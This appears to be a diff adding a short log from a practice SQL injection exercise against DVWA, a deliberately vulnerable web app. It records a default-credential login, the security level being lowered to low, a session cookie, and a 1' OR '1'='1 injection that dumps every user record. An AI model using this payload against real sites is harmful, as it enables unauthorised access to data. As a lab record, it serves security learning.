@@ -1,0 +1,13 @@
+== login DVWA admin/password ==
+HTTP/1.1 302 Found
+Location: index.php
+== ajusta security=low ==
+HTTP/1.1 302 Found
+Location: /dvwa/security.php
+== cookies ==
+alvo	FALSE	/	FALSE	0	PHPSESSID	9f3e7486f94798340f048939a16c7c08
+alvo	FALSE	/dvwa	FALSE	0	security	low
+== teste SQLi id=1 ==
+		<pre>ID: 1<br>First name: admin<br>Surname: admin</pre>
+== teste SQLi id=1 OR 1=1 ==
+		<pre>ID: 1' OR '1'='1<br>First name: admin<br>Surname: admin</pre><pre>ID: 1' OR '1'='1<br>First name: Gordon<br>Surname: Brown</pre><pre>ID: 1' OR '1'='1<br>First name: Hack<br>Surname: Me</pre><pre>ID: 1' OR '1'='1<br>First name: Pablo<br>Surname: Picasso</pre><pre>ID: 1' OR '1'='1<br>First name: Bob<br>Surname: Smith</pre>
